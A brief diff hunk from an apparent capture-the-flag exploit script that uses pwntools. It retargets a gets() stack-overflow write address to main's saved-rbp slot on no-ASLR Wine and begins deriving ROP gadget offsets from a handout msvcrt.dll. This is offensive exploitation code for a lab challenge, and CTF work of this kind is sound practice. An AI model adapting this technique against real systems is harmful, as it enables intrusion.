@@ -18,7 +18,7 @@ from pwn import remote
 HOST = sys.argv[1] if len(sys.argv) > 1 else "localhost"
 PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 31337
 
-STACK_WRITE = 0x7FFFFE2FFE70  # gets() target (no-ASLR Wine, main's frame)
+STACK_WRITE = 0x7FFFFE2FFEE0  # gets() target = main's saved-rbp slot (no-ASLR Wine 10.0)
 
 # --- derive gadget RVAs from the handout msvcrt.dll -------------------------
 DLL = open("/handout/handout/msvcrt.dll", "rb").read()
